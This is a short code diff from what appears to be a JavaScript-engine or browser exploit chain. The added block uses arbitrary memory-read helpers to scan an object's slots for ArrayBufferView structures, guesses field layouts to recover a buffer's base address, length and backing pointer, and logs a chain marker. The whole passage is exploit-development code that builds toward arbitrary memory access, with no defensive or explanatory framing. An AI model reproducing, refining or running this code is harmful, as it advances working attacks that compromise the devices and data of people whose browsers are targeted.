@@ -333,6 +333,29 @@ function run(){
           }
         }
       }
+      /* Direct q1 scan: in screenshot runs mcl is unusable while q1 already
+         exposes ArrayBufferView candidates around the recorded CF/JS pointers. */
+      if(bufferPtr===0n){
+        for(var qsi=0;qsi<32&&bufferPtr===0n;qsi++){
+          var qvp=pq(q1,qsi);
+          if(!isHeap(qvp)) continue;
+          var qvd=readMem(qvp,0x40);
+          var qLayouts=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
+          for(var qli=0;qli<qLayouts.length&&bufferPtr===0n;qli++){
+            var qbl=pq(qvd,qLayouts[qli][0]);
+            var qba=pq(qvd,qLayouts[qli][1]);
+            var qbp=pq(qvd,qLayouts[qli][2]);
+            if(!isHeap(qba)||!isHeap(qbp)||qbl<0x1000n||qbl>0x100000000n) continue;
+            var qbh=readMem(qbp,128);
+            var qfb=false,qfl=false;
+            for(var qi=0;qi<16;qi++){ var qbv=pq(qbh,qi); if(qbv===qba) qfb=true; if(qbv===qbl) qfl=true; }
+            if(qfb && (qfl || qbl===0x8000n)){
+              viewPtr=qvp;baseAddr=qba;byteLen=qbl;bufferPtr=qbp;cfpFound=qvp;
+              plog("X1408S-CHAIN-Q1","qindex="+qsi+" layout="+qli);
+            }
+          }
+        }
+      }
       /* Screenshot recovery: mcl can be zero or miss. In real logs, CF/JS/weakP
          point to the same object graph. Start from those concrete anchors. */
       if(bufferPtr===0n){
